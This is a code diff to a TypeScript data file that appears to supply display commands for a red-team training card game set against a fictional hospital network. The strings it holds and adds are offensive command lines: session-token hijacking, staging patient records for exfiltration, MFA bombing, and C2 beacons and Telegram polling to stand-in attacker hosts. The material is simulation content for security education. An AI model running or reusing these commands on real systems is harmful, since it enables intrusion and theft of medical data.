@@ -31,7 +31,7 @@ export interface TerminalEntry {
   schermo?: Schermo | null;
 }
 
-/** Realistic Kali Linux offensive commands for all 55 Red Team cards (K1-K7) */
+/** Realistic Kali Linux offensive commands for all 60 Red Team cards (K1-K7) */
 export const RED_CARD_COMMANDS: Record<string, string> = {
   // K1 — Reconnaissance
   'K1-01': 'googler --noprompt \'site:santavenera.lab filetype:pdf OR intitle:"index of"\'',
@@ -85,11 +85,16 @@ export const RED_CARD_COMMANDS: Record<string, string> = {
   'K5-03': 'linpeas.sh -a && sudo -l # privilege escalation -> SYSTEM/root',
   'K5-04': 'crackmapexec smb 10.10.20.0/24 -u admin -H $NTLM_HASH --exec-method wmiexec',
   'K5-05': 'wmic /node:ehr-db.santavenera.lab process call create "powershell -enc JAB..."',
+  'K5-06': "curl -s -b 'PHPSESSID=hijacked_tok' -H 'Authorization: Bearer eyJhbG...' https://portal.santavenera.lab/api/me",
+  'K5-07': 'tar -czf /tmp/.sv_stage.tar.gz /var/ehr/referti && openssl enc -aes-256-cbc -in /tmp/.sv_stage.tar.gz -out /tmp/.cache.bin',
+  'K5-08': 'mfa-bomb --target m.rossi@santavenera.lab --count 25 --spoof-it-helpdesk',
 
   // K6 — Command & Control
   'K6-01': 'sliver-client --mtls c2.red-ops.net --beacon https://ehr.santavenera.lab --jitter 30s',
   'K6-02': 'dnscat2 --dns server=ns1.red-ops.net,domain=cdn-sv.net --secret=sv2026',
   'K6-03': 'mirai-c2 --botnet iot_sv_cams --scan-telnet --enroll-nodes 42',
+  'K6-04': 'curl -s -X POST https://hooks.cloud-relay.example/v1/sync -H "Content-Type: application/json" -d \'{"node":"ehr-01","cmd":"poll"}\'',
+  'K6-05': "curl -s 'https://api.telegram.org/bot<TOKEN>/getUpdates?offset=-1' | jq -r '.result[].message.text'",
 
   // K7 — Actions on Objectives
   'K7-01': 'psql -h ehr-db.santavenera.lab -U ehr_ro -c "SELECT * FROM cartelle_cliniche LIMIT 50;"',
